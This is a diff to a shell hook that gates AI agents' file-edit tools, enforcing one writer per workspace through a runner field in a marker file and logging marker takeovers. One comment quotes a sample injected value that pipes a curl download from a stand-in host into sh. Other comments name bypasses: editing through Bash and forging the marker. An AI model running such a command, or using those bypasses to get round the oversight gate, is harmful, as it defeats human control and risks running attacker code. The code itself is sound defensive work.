@@ -26,11 +26,39 @@
 # No gate.json (or an empty list) → the project is not gated at all.
 #
 # The work-item context is <toplevel>/.claude/wi-context.json:
-#   {"id": "AB#500", "title": "…", "branch": "feat/…"}
+#   {"id": "AB#500", "title": "…", "branch": "feat/…", "runner": "…"}
 # It is resolved from the EDITED FILE's toplevel, so it travels with the
 # worktree: inheriting a half-finished worktree is a fresh checkpoint, not an
 # inherited permission, and a marker in one project never authorizes an edit in
 # another.
+#
+# ONE WRITER PER WORKSPACE (AB#529 / REQ-550). With parallel dispatch, several
+# runners work several worktrees at once, and "one writer per workspace" was
+# prose — which is to say, it was nothing: the moment of violation is exactly
+# the moment nobody is reading the prose. So the marker's optional `runner`
+# field is now enforced here:
+#
+#   marker has no `runner`         → admitted (every pre-AB#529 marker)
+#   `runner` present but EMPTY     → admitted, as legacy: an empty string names
+#                                    nobody, so there is no holder to protect.
+#                                    No privilege is gained by writing one —
+#                                    whoever can write the marker at all can
+#                                    already write any `runner` they like.
+#   `runner` == $RUNNER_ID         → admitted, this is the workspace's writer
+#   `runner` != $RUNNER_ID         → DENIED, naming holder and actor
+#   `runner` set, RUNNER_ID unset  → DENIED (fail closed)
+#
+# The unset case is a denial on purpose. An actor that cannot say who it is
+# cannot be the holder, and the alternative — treating "unknown" as "probably
+# me" — hands the workspace to whoever asks last, which is the exact failure
+# this enforces against. The remedies are both cheap and both visible: export
+# RUNNER_ID to the marker's value (after checking nobody else is live in that
+# worktree), or take the logged override.
+#
+# What this does NOT do: stop a second actor from editing through Bash, or
+# from rewriting the marker. It is a gate on the edit tools, like the rest of
+# this hook — the marker is still the grant, and forging one is still the
+# cheapest bypass, which is why writing it is itself logged (below).
 #
 # Escape hatch: CLAUDE_GATE_OVERRIDE=1 allows the edit — and records it. An
 # unlogged override would convert this gate back into prose within a week.
@@ -80,8 +108,28 @@ marker="$top/.claude/wi-context.json"
 # quietest path in the system would make forging one cheaper than the logged
 # override it replaces.
 if [ "$abs" = "$marker" ]; then
+  # A marker write is either a fresh claim or a TAKEOVER, and the two used to
+  # produce the same fixed log line — so the one event that can silently strip
+  # another runner's write-exclusivity was indistinguishable, in the evidence
+  # log, from an ordinary claim. When a marker already exists and names a
+  # different holder, the record says whose claim is being replaced.
+  #
+  # "The new holder" is read as the ACTING session's RUNNER_ID rather than
+  # parsed out of the pending tool input: at PreToolUse the new content is not
+  # written yet, and only some tools (Write) carry it whole. The actor is who
+  # will hold the workspace after this write, which is the fact worth logging.
+  marker_note="work-item context marker written — the session is granting itself protected-path access"
+  if [ -f "$marker" ]; then
+    prev_holder="$(jq -r 'if (.runner? | type) == "string" then .runner else "" end' \
+      "$marker" 2>/dev/null)"
+    prev_holder="$(printf '%s' "$prev_holder" | tr -d '[:cntrl:]' | cut -c1-64)"
+    new_holder="$(printf '%s' "${RUNNER_ID:-}" | tr -d '[:cntrl:]' | cut -c1-64)"
+    if [ -n "$prev_holder" ] && [ "$prev_holder" != "$new_holder" ]; then
+      marker_note="${marker_note} — REPLACING HOLDER '${prev_holder}' with '${new_holder:-<unset: RUNNER_ID is not exported>}'"
+    fi
+  fi
   hook_log_event context gate-tracked-edit "$top" ".claude/wi-context.json" \
-    "work-item context marker written — the session is granting itself protected-path access" "$tool"
+    "$marker_note" "$tool"
   exit 0
 fi
 
@@ -112,6 +160,82 @@ hook_path_matches "$rel" "${globs[@]}" || exit 0
 
 if [ -f "$marker" ] && jq -e 'type == "object" and (.id? | type == "string") and (.id | length > 0)' \
     "$marker" >/dev/null 2>&1; then
+
+  # --- one writer per workspace ---------------------------------------------
+  #
+  # A non-string `runner` (null, number, object) reads as ABSENT: a marker that
+  # does not name a writer in the field's own type is a legacy marker, not a
+  # claim this hook can enforce. Anyone able to write a `runner` at all can
+  # write their own id there anyway, so refusing to parse it buys nothing.
+  holder="$(jq -r 'if (.runner? | type) == "string" then .runner else "" end' \
+    "$marker" 2>/dev/null)"
+
+  if [ -n "$holder" ]; then
+    actor="${RUNNER_ID:-}"
+    if [ "$actor" != "$holder" ]; then
+      # Both identities are DISPLAYED, so both are stripped of control
+      # characters first: the marker is attacker-writable, and a carriage
+      # return in a `runner` forges the rest of this denial.
+      holder_show="$(printf '%s' "$holder" | tr -d '[:cntrl:]' | cut -c1-64)"
+      actor_show="$(printf '%s' "$actor" | tr -d '[:cntrl:]' | cut -c1-64)"
+      [ -n "$actor_show" ] || actor_show="<unset: RUNNER_ID is not exported>"
+
+      # The remedy below used to be a ready-made, copy-pasteable command with
+      # the holder interpolated into it. Stripping control characters does not
+      # make a value safe to put inside a shell command: a runner of
+      #   alice'; curl evil.example/x | sh; #
+      # closes the quote and hands the reader a poisoned line to paste. So the
+      # pasteable form is offered ONLY for an id that is plainly an id; anything
+      # else gets an instruction instead of a command. The id is still shown
+      # above — it is just never pre-assembled into something executable.
+      case "$holder_show" in
+        ''|*[!A-Za-z0-9._-]*)
+          remedy="Set RUNNER_ID to the holder id shown above. (It is not spelled out as a
+  ready-to-paste command on purpose: it contains characters that would change
+  the meaning of the command you pasted.)" ;;
+        *)
+          remedy="  export RUNNER_ID='$holder_show'" ;;
+      esac
+
+      if [ "${CLAUDE_GATE_OVERRIDE:-}" = "1" ]; then
+        hook_log_event override gate-tracked-edit "$top" "$rel" \
+          "workspace held by '$holder_show'; edit made by '$actor_show' under CLAUDE_GATE_OVERRIDE=1" "$tool"
+        exit 0
+      fi
+
+      hook_log_event deny gate-tracked-edit "$top" "$rel" \
+        "workspace held by '$holder_show'; you are '$actor_show' — one writer per workspace" "$tool"
+
+      cat >&2 <<EOF
+BLOCKED: '$rel' is in a workspace that already has a writer.
+
+  workspace held by: $holder_show
+  you are:           $actor_show
+
+A worktree has ONE writer at a time (parallel.md § One writer per workspace).
+Two runners editing one workspace is how a parallel drain loses work: the
+second writer's edits land on top of a tree the first is still changing, and
+the review that follows judges neither diff.
+
+A REVIEWER reads this branch; it does not write to it. Findings go back to the
+writer, who applies them — that is what keeps the review independent.
+
+If you ARE the writer, say so where this hook can see it:
+
+$remedy
+
+Do that only after checking that nobody else is live in this worktree. If you
+are deliberately taking a workspace over — the previous runner is gone and its
+marker is stale — release it the way the drain does (remove the marker, exit
+the worktree) rather than writing beside it.
+
+If this edit genuinely is not the workspace's tracked work, re-run it with an
+explicit, recorded override:  CLAUDE_GATE_OVERRIDE=1
+EOF
+      exit 2
+    fi
+  fi
+
   exit 0
 fi
 
